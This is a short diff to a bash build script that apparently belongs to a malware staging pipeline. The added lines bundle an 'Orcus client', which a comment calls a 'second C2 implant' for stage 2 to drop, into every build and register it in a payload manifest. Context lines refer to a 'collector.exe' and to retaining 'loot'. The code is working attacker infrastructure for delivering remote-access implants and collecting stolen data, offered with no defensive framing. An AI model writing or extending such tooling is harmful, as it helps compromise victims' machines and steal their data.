@@ -57,9 +57,16 @@ if [[ -f "$ROOT/base/collector.exe" ]]; then
 else
     LOOT_ARG=()
 fi
+# Orcus client (second C2 implant) rides every build; stage 2 drops it.
+if [[ -f "$ROOT/base/orcus_client.exe" ]]; then
+    cp -f "$ROOT/base/orcus_client.exe" "$OUT/orcus.exe"
+    ORCUS_ARG=(--orcus "/$BUILD_ID/orcus.exe")
+else
+    ORCUS_ARG=()
+fi
 
 python3 "$ROOT/tools/write_manifest.py" \
-    --build-id "$BUILD_ID" --launch "$LAUNCH" "${LOOT_ARG[@]}" \
+    --build-id "$BUILD_ID" --launch "$LAUNCH" "${LOOT_ARG[@]}" "${ORCUS_ARG[@]}" \
     --out "$PAYLOAD/manifest.txt"
 
 # Prune: keep 48h of previous builds, 7 days of loot.
